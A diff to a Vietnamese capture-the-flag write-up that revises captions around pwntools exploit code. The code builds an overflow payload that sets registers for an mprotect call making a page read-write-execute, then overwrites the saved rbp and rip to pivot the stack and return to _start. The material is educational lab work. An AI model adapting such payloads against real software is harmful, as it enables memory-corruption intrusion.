@@ -1007,36 +1007,36 @@ Thiết lập thanh ghi và gọi syscall:
 
 Payload thiết lập thanh ghi:
 
-Đưa syscall number của protect vào ax
+Đưa syscall number của mprotect vào ax:
 ```py
 payload=b'a'*0x34
 payload+=p64(0x0a)	# ax
 ```
 
-Đổi quyền thành `read-write-execute`
+Đổi quyền thành `read-write-execute`:
 ```py
 payload=payload.ljust(0x7d,b'a')
 payload+=p64(7)      # rdx
 ```
 
-Đổi nguyên trang kích thước 0x1000
+Kích thước 0x1000:
 ```py
 payload=payload.ljust(0xc9,b'a')
 payload+=p64(0x1000)  # rsi
 ```
 
-Đưa địa chỉ binary muốn đổi quyền vào
+Đưa địa chỉ binary muốn đổi quyền vào:
 ```py
 payload=payload.ljust(0xed,b'a')
 payload+=p64(page)    # rdi
 ```
 
+Cuối cùng là thay đổi saved rbp để stack pivot đến phân vùng binary và quay lại hàm `_start` để thực thi:
 ```py
 payload=payload.ljust(0x100,b'a')
 payload+=p64(pos+0x100)  #saved rbp
 
 payload+=p64(exe.sym['_start']+4)  #saved rip
-# Khi gọi mprotect xong thì ret quay về _start để nhập tiếp 
 
 p.send(payload)
 ```
